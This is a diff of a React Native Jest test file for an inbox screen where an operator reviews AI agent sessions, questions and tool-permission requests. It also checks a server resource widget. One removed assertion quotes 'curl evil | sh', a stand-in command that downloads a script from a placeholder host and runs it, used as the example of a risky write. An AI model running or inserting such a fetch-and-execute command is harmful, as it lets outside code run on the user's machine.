@@ -10,28 +10,25 @@ jest.mock('expo-crypto', () => {
   let n = 0;
   return { randomUUID: jest.fn(() => `reply-${String((n += 1))}`) };
 });
-jest.mock('../../lib/voiceShortcut', () => ({ dispatchVerityShortcut: jest.fn() }));
-const mockCapture = { enabled: true, scope: 'account' as string | null };
-jest.mock('../../lib/taskPreferences', () => ({
-  useTaskPreferences: () => ({ enabled: mockCapture.enabled }),
-}));
+const mockCapture = { scope: 'account' as string | null };
 jest.mock('../../lib/tasksStore', () => ({ taskAccountScope: () => mockCapture.scope }));
 
-import type {
-  InboxItem,
-  ProjectRecord,
-  SessionSummary,
-  UpcomingMeeting,
-  VerityClient,
+import {
+  VerityApiError,
+  type InboxItem,
+  type ProjectRecord,
+  type SessionSummary,
+  type UpcomingMeeting,
+  type VerityClient,
 } from '@verity/mobile';
 import { act, fireEvent, render, screen, within } from '@testing-library/react-native';
-import { Alert, StyleSheet } from 'react-native';
+import { Alert, ScrollView, StyleSheet } from 'react-native';
 import { darkTheme, lightTheme } from '../../theme/tokens';
 import { router } from 'expo-router';
 import { randomUUID } from 'expo-crypto';
 
-import { dispatchVerityShortcut } from '../../lib/voiceShortcut';
 import { HomeInbox, InboxCard, RESUME_PROMPT, replyFor } from './HomeInbox';
+import { INBOX_LINE_CLAMP } from '../inbox/InboxFeed';
 
 const ZERO_USAGE = {
   inputTokens: 0,
@@ -81,17 +78,22 @@ function fakeClient(meetings: Promise<UpcomingMeeting[]> = Promise.resolve([])) 
       dismissed ? [key] : [],
     ),
     setProjectInboxDismissed: jest.fn(async () => [] as string[]),
+    // Not an administrator: the server widget asks once and stays hidden.
+    getHostResources: jest.fn(() =>
+      Promise.reject(new VerityApiError(403, 'Administrator access required')),
+    ),
   };
 }
 
 async function renderInbox(
   sessions: SessionSummary[],
   client = fakeClient(),
-  extra: { selectedSessionId?: string; onOpenVerity?: () => void; projects?: ProjectRecord[] } = {},
+  extra: { selectedSessionId?: string; projects?: ProjectRecord[] } = {},
 ) {
   const onOpenSession = jest.fn();
   const onRepairProject = jest.fn();
   const onCountChange = jest.fn();
+  const onOpenSharedKnowledge = jest.fn();
   const view = render(
     <HomeInbox
       client={client as unknown as VerityClient}
@@ -102,12 +104,13 @@ async function renderInbox(
       onOpenSession={onOpenSession}
       onRepairProject={onRepairProject}
       onCountChange={onCountChange}
+      onOpenSharedKnowledge={onOpenSharedKnowledge}
       {...extra}
     />,
   );
   // Let the calendar read settle, as a screen would before anyone taps.
   await act(async () => undefined);
-  return { ...view, client, onOpenSession, onRepairProject, onCountChange };
+  return { ...view, client, onOpenSession, onRepairProject, onCountChange, onOpenSharedKnowledge };
 }
 
 const question = session('form', {
@@ -119,13 +122,14 @@ const question = session('form', {
 
 beforeEach(() => {
   jest.clearAllMocks();
-  mockCapture.enabled = true;
   mockCapture.scope = 'account';
 });
 
 it('says so when nothing needs the operator', async () => {
   const { onCountChange } = await renderInbox([session('quiet')]);
   expect(await screen.findByText('Nothing needs you right now.')).toBeTruthy();
+  // The line waits for the sections' first report; an empty list must still send one.
+  expect(screen.getByTestId('home-quiet')).toBeTruthy();
   expect(screen.queryByText('For you')).toBeNull();
   expect(onCountChange).toHaveBeenLastCalledWith(0);
 });
@@ -133,7 +137,7 @@ it('says so when nothing needs the operator', async () => {
 it('answers a question in place and hides it until the session moves on', async () => {
   const { client, onCountChange } = await renderInbox([question]);
   expect(await screen.findByText(/Which validation library\?$/)).toBeTruthy();
-  expect(screen.getByTestId('home-summary').props.children).toBe('1 question');
+  expect(onCountChange).toHaveBeenLastCalledWith(1);
   await act(async () => {
     fireEvent.press(screen.getByRole('button', { name: 'Zod' }));
   });
@@ -212,6 +216,7 @@ it('removes a long-answer sheet when another client resolves the question', asyn
   expect(screen.getByText(label)).toBeTruthy();
   rerender(
     <HomeInbox
+      onOpenSharedKnowledge={jest.fn()}
       client={client as unknown as VerityClient}
       sessions={[session('form')]}
       projects={[project]}
@@ -315,10 +320,42 @@ it('decides a described permission without opening the session', async () => {
     }),
   ]);
   const allow = await screen.findByRole('button', { name: 'Allow once' });
+  expect(screen.getByText('Allow WebFetch?').props.numberOfLines).toBeUndefined();
+  expect(screen.getByTestId('inbox-line-code').props.children).toBe('https://api.exa.ai');
+  expect(screen.getByTestId('inbox-line-code').props.numberOfLines).toBeUndefined();
+  expect(screen.queryByTestId('inbox-request')).toBeNull();
   await act(async () => {
     fireEvent.press(allow);
   });
   expect(client.decidePermission).toHaveBeenCalledWith('egress', 't1', { behavior: 'allow' });
+});
+
+it('shows an unknown summary once and opens its session without approving', async () => {
+  const { client, onOpenSession } = await renderInbox([
+    session('firewall', {
+      status: 'awaiting_input',
+      permissionAwaitingInput: true,
+      pendingPermissions: ['repair'],
+      pendingPermissionRequests: [
+        {
+          toolUseId: 'repair',
+          tool: 'unknown_repair',
+          riskClass: 'ask',
+          input: {
+            summary: 'The investigation found the build failure. '.repeat(40),
+            changes: ['DNS helper'],
+          },
+        },
+      ],
+    }),
+  ]);
+  const review = await screen.findByRole('button', { name: 'Review' });
+  expect(screen.getAllByText(/^The investigation/)).toHaveLength(1);
+  expect(screen.queryByTestId('inbox-request')).toBeNull();
+  expect(screen.queryByRole('button', { name: 'Allow once' })).toBeNull();
+  fireEvent.press(review);
+  expect(onOpenSession).toHaveBeenCalledWith('firewall');
+  expect(client.decidePermission).not.toHaveBeenCalled();
 });
 
 it('opens the session for answers it cannot give in place', async () => {
@@ -355,6 +392,7 @@ it('opens a project and hands repair to the overview', async () => {
   const onRepairProject = jest.fn();
   render(
     <HomeInbox
+      onOpenSharedKnowledge={jest.fn()}
       client={fakeClient() as unknown as VerityClient}
       sessions={[]}
       projects={[broken as ProjectRecord]}
@@ -371,12 +409,6 @@ it('opens a project and hands repair to the overview', async () => {
   expect(screen.queryByRole('button', { name: 'Open' })).toBeNull();
   fireEvent.press(screen.getByText('acme/website'));
   expect(router.push).toHaveBeenCalledWith({ pathname: '/project/[id]', params: { id: 'broken' } });
-});
-
-it('opens Verity from "Tell Verity"', async () => {
-  await renderInbox([]);
-  fireEvent.press(await screen.findByRole('button', { name: 'Tell Verity' }));
-  expect(dispatchVerityShortcut).toHaveBeenCalledWith();
 });
 
 it('maps every network answer to the push-reply route it reuses', () => {
@@ -400,15 +432,7 @@ it('maps every network answer to the push-reply route it reuses', () => {
   expect(replyFor({ kind: 'open_session', label: 'Open', sessionId: 's' })).toBeNull();
 });
 
-it('hides "Tell Verity" while quick capture cannot open', async () => {
-  mockCapture.enabled = false;
-  await renderInbox([]);
-  expect(screen.queryByRole('button', { name: 'Tell Verity' })).toBeNull();
-});
-
-it('shows a permission’s whole command next to Allow and its raw input one tap away', async () => {
-  // Home opened on a JSON dump for every tool without its own summary.
-  const command = Array.from({ length: 30 }, (_, i) => `step ${String(i)}`).join(' && ');
+it('keeps commands out of the overview and opens their session for review', async () => {
   await renderInbox([
     session('shell', {
       status: 'awaiting_input',
@@ -419,30 +443,24 @@ it('shows a permission’s whole command next to Allow and its raw input one tap
           toolUseId: 't1',
           tool: 'Bash',
           riskClass: 'ask',
-          // A field no tool summary shows: approving must not hide it.
-          input: { command, description: 'hidden-detail' },
+          input: {
+            command: 'python /work/very-long-script.py --many-arguments',
+            description: 'Run evaluation',
+          },
         },
       ],
     }),
   ]);
-  await screen.findByRole('button', { name: 'Allow once' });
-  // The command is read whole, never squashed to a headline: its tail is the risk.
-  const line = screen.getByTestId('inbox-line-code');
-  expect(line.props.numberOfLines).toBeUndefined();
-  expect(line.props.children).toBe(command);
-  expect(screen.queryByText(/"command"/)).toBeNull();
-  // Every other field still travels with Allow, unclipped, behind one tap.
+  await screen.findByRole('button', { name: 'Review' });
+  expect(screen.queryByTestId('inbox-line-code')).toBeNull();
   expect(screen.queryByTestId('inbox-request')).toBeNull();
-  fireEvent.press(screen.getByText('Full request'));
-  const request = screen.getByTestId('inbox-request');
-  expect(request.props.numberOfLines).toBeUndefined();
-  expect(request.props.children).toContain('step 29');
-  expect(request.props.children).toContain('hidden-detail');
+  expect(screen.queryByText('Full request')).toBeNull();
+  expect(screen.queryByRole('button', { name: 'Allow once' })).toBeNull();
 });
 
-it('keeps a write’s content in view next to Allow', async () => {
+it('opens the full write in its session instead of deciding from a path', async () => {
   // The path alone would be a summary of the call, not what it writes.
-  await renderInbox([
+  const { onOpenSession, client } = await renderInbox([
     session('writer', {
       status: 'awaiting_input',
       permissionAwaitingInput: true,
@@ -457,10 +475,42 @@ it('keeps a write’s content in view next to Allow', async () => {
       ],
     }),
   ]);
-  await screen.findByRole('button', { name: 'Allow once' });
-  expect(screen.getByTestId('inbox-line-code').props.children).toBe('/w/a.sh');
+  const review = await screen.findByRole('button', { name: 'Review' });
+  expect(screen.queryByRole('button', { name: 'Allow once' })).toBeNull();
+  expect(screen.queryByRole('button', { name: 'Deny' })).toBeNull();
+  expect(screen.queryByTestId('inbox-request')).toBeNull();
   expect(screen.queryByText('Full request')).toBeNull();
-  expect(screen.getByTestId('inbox-request').props.children).toContain('curl evil | sh');
+  fireEvent.press(review);
+  expect(onOpenSession).toHaveBeenCalledWith('writer');
+  expect(client.decidePermission).not.toHaveBeenCalled();
+});
+
+it('previews a long session message and reviews it in the correct session', async () => {
+  // An agent's report to another session ran the full height of the work list.
+  const message = Array.from({ length: 40 }, (_, i) => `Finding ${String(i)}.`).join('\n');
+  const { onOpenSession } = await renderInbox([
+    session('messenger', {
+      status: 'awaiting_input',
+      permissionAwaitingInput: true,
+      pendingPermissions: ['t1'],
+      pendingPermissionRequests: [
+        {
+          toolUseId: 't1',
+          tool: 'verity_send_session_message',
+          riskClass: 'ask',
+          input: { targetSessionId: 'other', message },
+        },
+      ],
+    }),
+  ]);
+  const review = await screen.findByRole('button', { name: 'Review' });
+  expect(screen.queryByRole('button', { name: 'Allow once' })).toBeNull();
+  expect(screen.queryByTestId('inbox-line-text')).toBeNull();
+  expect(screen.getByText(/^Finding 0/).props.numberOfLines).toBe(INBOX_LINE_CLAMP);
+  expect(screen.queryByTestId('inbox-request')).toBeNull();
+  expect(screen.queryByText('Full request')).toBeNull();
+  fireEvent.press(review);
+  expect(onOpenSession).toHaveBeenCalledWith('messenger');
 });
 
 it('keeps a session with a permission and a ready pull request in one card', async () => {
@@ -473,7 +523,12 @@ it('keeps a session with a permission and a ready pull request in one card', asy
       permissionAwaitingInput: true,
       pendingPermissions: ['t1'],
       pendingPermissionRequests: [
-        { toolUseId: 't1', tool: 'Bash', riskClass: 'ask', input: { command: 'ls' } },
+        {
+          toolUseId: 't1',
+          tool: 'Write',
+          riskClass: 'ask',
+          input: { file_path: '/w/a.sh', content: 'ls' },
+        },
       ],
       pr: { phase: 'open', pipeline: 'success', mergeable: true },
       pullRequest: {
@@ -498,7 +553,7 @@ it('keeps a session with a permission and a ready pull request in one card', asy
   expect(needs.queryByText('Unread')).toBeNull();
 });
 
-it('words a secret run first and keeps its full request one tap away', async () => {
+it('shows only a compact secret-run approval with a session review action', async () => {
   // Home showed "Verity · Secret · Run" over a JSON dump, while the session asked
   // which secrets would go to which command.
   await renderInbox([
@@ -519,16 +574,18 @@ it('words a secret run first and keeps its full request one tap away', async () 
       ],
     }),
   ]);
-  expect(await screen.findByText('Run trusted command with KUBECONFIG?')).toBeOnTheScreen();
-  expect(screen.getByTestId('inbox-line-code').props.children).toBe(
-    '"/usr/local/bin/cluster-inspect" "job" "e2e"',
-  );
-  expect(screen.getByTestId('inbox-line-text').props.children).toContain(
-    'KUBECONFIG as a file at KUBECONFIG_FILE',
-  );
+  expect(await screen.findByText(/Run trusted command with KUBECONFIG\?/)).toBeOnTheScreen();
+  expect(screen.queryByTestId('inbox-line-code')).toBeNull();
+  expect(screen.queryByTestId('inbox-line-text')).toBeNull();
   expect(screen.queryByTestId('inbox-request')).toBeNull();
-  fireEvent.press(screen.getByText('Full request'));
-  expect(screen.getByTestId('inbox-request').props.children).toContain('"secretAlias"');
+  expect(screen.queryByText('Full request')).toBeNull();
+  expect(screen.queryByRole('button', { name: 'Allow once' })).toBeNull();
+  expect(screen.getByRole('button', { name: 'Review' })).toBeOnTheScreen();
+  // With nothing to decide in place, a card only broke the list: no lead mark,
+  // the tag beside a wrapping title, no chevron. It is a row like the plan's.
+  const needs = within(screen.getByTestId('work-needs-you'));
+  expect(needs.queryByTestId('inbox-item-permission')).toBeNull();
+  expect(needs.getByText('Permission')).toBeOnTheScreen();
 });
 
 describe('dismissing', () => {
@@ -546,7 +603,6 @@ describe('dismissing', () => {
       true,
     );
     expect(screen.queryByText(/Which validation library\?$/)).toBeNull();
-    expect(screen.getByTestId('home-summary').props.children).toBe('Nothing needs you right now.');
     expect(onCountChange).toHaveBeenLastCalledWith(0);
     expect(screen.getByRole('button', { name: '1 hidden' })).toBeTruthy();
   });
@@ -627,16 +683,36 @@ describe('dismissing', () => {
   });
 });
 
-it('opens Verity’s page from her header only when Home is given the way there', async () => {
-  const onOpenVerity = jest.fn();
-  await renderInbox([], fakeClient(), { onOpenVerity });
-  fireEvent.press(screen.getByTestId('home-verity'));
-  expect(onOpenVerity).toHaveBeenCalled();
+it('has no way to Verity of its own; the floating V is the one way to her', async () => {
+  await renderInbox([question]);
+  await screen.findByText(/Which validation library\?$/);
+  expect(screen.queryByRole('button', { name: /^Verity/ })).toBeNull();
+  expect(screen.queryByRole('button', { name: 'Tell Verity' })).toBeNull();
 });
 
-it('keeps Verity’s header a plain identity without a page to open', async () => {
-  await renderInbox([]);
-  expect(screen.queryByTestId('home-verity')).toBeNull();
+it('ends with Shared knowledge, below the work, opened directly', async () => {
+  const { onOpenSharedKnowledge } = await renderInbox([question]);
+  await screen.findByText(/Which validation library\?$/);
+  // A row placed above the work would push the sessions down on every visit.
+  const order: string[] = [];
+  const walk = (node: unknown) => {
+    if (node === null || typeof node !== 'object') return;
+    if (Array.isArray(node)) return node.forEach(walk);
+    const { props, children } = node as { props?: { testID?: string }; children?: unknown };
+    if (props?.testID) order.push(props.testID);
+    walk(children);
+  };
+  walk(screen.toJSON());
+  expect(order.indexOf('home-shared-knowledge')).toBeGreaterThan(order.indexOf('project-work'));
+  expect(order.indexOf('project-work')).toBeGreaterThan(-1);
+  fireEvent.press(screen.getByRole('button', { name: /^Shared knowledge/ }));
+  expect(onOpenSharedKnowledge).toHaveBeenCalledTimes(1);
+});
+
+it('says nothing needs the operator only while every section is empty', async () => {
+  await renderInbox([question]);
+  await screen.findByText(/Which validation library\?$/);
+  expect(screen.queryByTestId('home-quiet')).toBeNull();
 });
 
 it('shows a waiting mockup review as a normal action rather than a problem', async () => {
@@ -697,6 +773,7 @@ it('moves a Home session from work to a question and back without refreshing', a
   const { rerender, client, onOpenSession, onRepairProject } = await renderInbox([running]);
   const page = (sessions: SessionSummary[]) => (
     <HomeInbox
+      onOpenSharedKnowledge={jest.fn()}
       client={client as unknown as VerityClient}
       sessions={sessions}
       projects={[project]}
@@ -726,9 +803,10 @@ it('leads with the permission and names the session’s question on the same car
   };
   const { onCountChange } = await renderInbox([waiting]);
   const needs = within(screen.getByTestId('work-needs-you'));
-  expect(needs.getByText('Permission needed')).toBeTruthy();
-  expect(needs.getAllByTestId(/^inbox-item-/)).toHaveLength(1);
-  expect(needs.getByTestId('inbox-also')).toHaveTextContent('Also waiting: Question');
+  // Nothing to decide in place, so the session is one row naming both.
+  expect(needs.getAllByText(/Permission needed/)).toHaveLength(1);
+  expect(needs.getByText(/Permission needed · Also waiting: Question/)).toBeTruthy();
+  expect(needs.queryByText('Which validation library?')).toBeNull();
   expect(needs.queryByRole('button', { name: 'Zod' })).toBeNull();
   expect(onCountChange).toHaveBeenLastCalledWith(1);
 });
@@ -759,6 +837,7 @@ it('keeps read results in place, appends new results and clears them only on exp
   const second = session('second-result', { eventCount: 6, lastSeenEventCount: 3 });
   const page = (sessions: SessionSummary[], layoutRevision = 0) => (
     <HomeInbox
+      onOpenSharedKnowledge={jest.fn()}
       client={client as unknown as VerityClient}
       sessions={sessions}
       projects={[project]}
@@ -787,11 +866,12 @@ it('keeps read results in place, appends new results and clears them only on exp
     'first-result, acme/website',
     'second-result, acme/website, new answer',
   ]);
-  expect(screen.getByTestId('home-summary')).toHaveTextContent(/1 new results/);
   view.rerender(page([read, { ...second, lastSeenEventCount: 6 }]));
   expect(labels()).toEqual(['first-result, acme/website', 'second-result, acme/website']);
   view.rerender(page([read, { ...second, lastSeenEventCount: 6 }], 1));
   expect(screen.queryByTestId('work-results')).toBeNull();
+  expect(within(screen.getByTestId('work-recent')).getByText('first-result')).toBeTruthy();
+  expect(within(screen.getByTestId('work-recent')).getByText('second-result')).toBeTruthy();
 });
 
 it('appends a session to its destination category and keeps live actions current', async () => {
@@ -800,6 +880,7 @@ it('appends a session to its destination category and keeps live actions current
   const worker = session('worker', { status: 'running' });
   const page = (sessions: SessionSummary[]) => (
     <HomeInbox
+      onOpenSharedKnowledge={jest.fn()}
       client={client as unknown as VerityClient}
       sessions={sessions}
       projects={[project]}
@@ -827,11 +908,33 @@ it('appends a session to its destination category and keeps live actions current
   expect(screen.getAllByText('result')).toHaveLength(1);
 });
 
+it('lists recent sessions the sections above do not hold, newest first', async () => {
+  const running = session('working', { status: 'running', lastActivityAt: 90 });
+  const unread = session('unread', { eventCount: 8, lastSeenEventCount: 2, lastActivityAt: 80 });
+  const quiet = Array.from({ length: 12 }, (_, index) =>
+    session(`quiet-${String(index)}`, {
+      lastMessageAt: index + 1,
+      lastActivityAt: 100 - index,
+    }),
+  );
+  await renderInbox([...quiet, running, unread]);
+  const recent = within(screen.getByTestId('work-recent'));
+  expect(screen.getByText('Recent')).toBeTruthy();
+  // Newest first, the two oldest dropped by the limit, and nothing shown twice.
+  expect(recent.getAllByText(/^quiet-/).map((row) => row.props.children as string)).toEqual(
+    Array.from({ length: 10 }, (_, index) => `quiet-${String(11 - index)}`),
+  );
+  expect(recent.queryByText('working')).toBeNull();
+  expect(recent.queryByText('unread')).toBeNull();
+  expect(screen.getAllByText('working')).toHaveLength(1);
+});
+
 it('drops retained results when they leave the project, are archived or deleted', async () => {
   const client = fakeClient();
   const unread = session('retained', { eventCount: 5, lastSeenEventCount: 2 });
   const page = (sessions: SessionSummary[], projects = [project]) => (
     <HomeInbox
+      onOpenSharedKnowledge={jest.fn()}
       client={client as unknown as VerityClient}
       sessions={sessions}
       projects={projects}
@@ -847,7 +950,8 @@ it('drops retained results when they leave the project, are archived or deleted'
   view.rerender(page([read]));
   expect(screen.getByText('retained')).toBeTruthy();
   view.rerender(page([{ ...read, projectId: 'other' }]));
-  expect(screen.queryByText('retained')).toBeNull();
+  expect(screen.queryByTestId('work-results')).toBeNull();
+  expect(within(screen.getByTestId('work-recent')).getByText('retained')).toBeTruthy();
   view.rerender(page([unread]));
   view.rerender(page([read], [{ ...project, archived: true }]));
   expect(screen.queryByText('retained')).toBeNull();
@@ -867,6 +971,14 @@ it('draws a decision card as an entry of the work group, filled when selected', 
     ...question,
     sessionId: 'permission',
     pendingPermissions: ['permission-1'],
+    pendingPermissionRequests: [
+      {
+        toolUseId: 'permission-1',
+        tool: 'Write',
+        riskClass: 'ask',
+        input: { file_path: '/w/a.sh', content: 'ls' },
+      },
+    ],
     permissionAwaitingInput: true,
   });
   await renderInbox([waiting], fakeClient(), { selectedSessionId: waiting.sessionId });
@@ -883,4 +995,84 @@ it('draws a decision card as an entry of the work group, filled when selected', 
   expect(permissionCard.borderRadius).toBe(0);
   expect(permissionCard.backgroundColor).toBe(lightTheme.colors.surfaceAlt);
   expect(permissionCard.shadowColor).toBeUndefined();
+});
+
+// "Needs you" mixed a loose status dot on rows with cards that led with nothing,
+// so the entries started at three different insets. Every entry now leads with
+// its session's tile, and what it waits for sits on the tile's corner.
+it('leads every Needs you entry with the session tile and its corner mark', async () => {
+  const permission = session('permission', {
+    status: 'awaiting_input',
+    permissionAwaitingInput: true,
+    pendingPermissions: ['t1'],
+    pendingPermissionRequests: [
+      {
+        toolUseId: 't1',
+        tool: 'Write',
+        riskClass: 'ask',
+        input: { file_path: '/w/a.sh', content: 'ls' },
+      },
+    ],
+  });
+  await renderInbox([question, permission]);
+  const needs = within(await screen.findByTestId('work-needs-you'));
+  // An idle session with an open question: its corner takes the tag's tone.
+  expect(needs.getByTestId('work-waiting-form')).toBeOnTheScreen();
+  // The permission card leads with the same tile as the rows, the agent's "?" on it.
+  const card = within(needs.getByTestId('inbox-item-permission'));
+  expect(card.getByTestId('work-agent-permission')).toBeOnTheScreen();
+  expect(card.getByLabelText('Waiting for you')).toBeOnTheScreen();
+});
+
+// The server widget once landed under the project list instead of here; it
+// belongs on Home, below everything else, Shared knowledge included.
+it('places the server widget last and scrolls to it after toggling details', async () => {
+  const client = fakeClient();
+  client.getHostResources.mockResolvedValue({
+    observedAt: '2026-11-28T09:08:00.000Z',
+    cpu: { percent: 46, cores: 8 },
+    memory: { usedBytes: 5, totalBytes: 16 },
+    disk: null,
+  } as never);
+  await renderInbox([question], client);
+  expect(await screen.findByTestId('host-figures')).toBeOnTheScreen();
+  const order = screen.UNSAFE_root.findAll(
+    (node) =>
+      typeof node.type === 'string' &&
+      (node.props.testID === 'home-shared-knowledge' || node.props.testID === 'host-resources'),
+  ).map((node) => node.props.testID as string);
+  expect(order).toEqual(['home-shared-knowledge', 'host-resources']);
+
+  const scrollToEnd = jest.spyOn(ScrollView.prototype, 'scrollToEnd').mockImplementation(() => {});
+  try {
+    const card = screen.getByTestId('host-resources');
+    const layoutCard = (height: number, y = 550) =>
+      fireEvent(card, 'layout', { nativeEvent: { layout: { y, height } } });
+    const toggle = screen.getByRole('button', { name: /^Server, CPU/ });
+    layoutCard(50);
+    expect(scrollToEnd).not.toHaveBeenCalled();
+
+    fireEvent.press(toggle);
+    expect(screen.getByTestId('host-cpu')).toBeOnTheScreen();
+    layoutCard(50, 540);
+    expect(scrollToEnd).not.toHaveBeenCalled();
+    layoutCard(150);
+    expect(scrollToEnd).toHaveBeenCalledWith({ animated: true });
+
+    layoutCard(150);
+    expect(scrollToEnd).toHaveBeenCalledTimes(1);
+
+    fireEvent.press(toggle);
+    expect(screen.queryByTestId('host-cpu')).toBeNull();
+    layoutCard(50);
+    expect(scrollToEnd).toHaveBeenCalledTimes(2);
+    expect(scrollToEnd).toHaveBeenLastCalledWith({ animated: true });
+
+    fireEvent.press(toggle);
+    fireEvent.press(toggle);
+    layoutCard(50);
+    expect(scrollToEnd).toHaveBeenCalledTimes(2);
+  } finally {
+    scrollToEnd.mockRestore();
+  }
 });
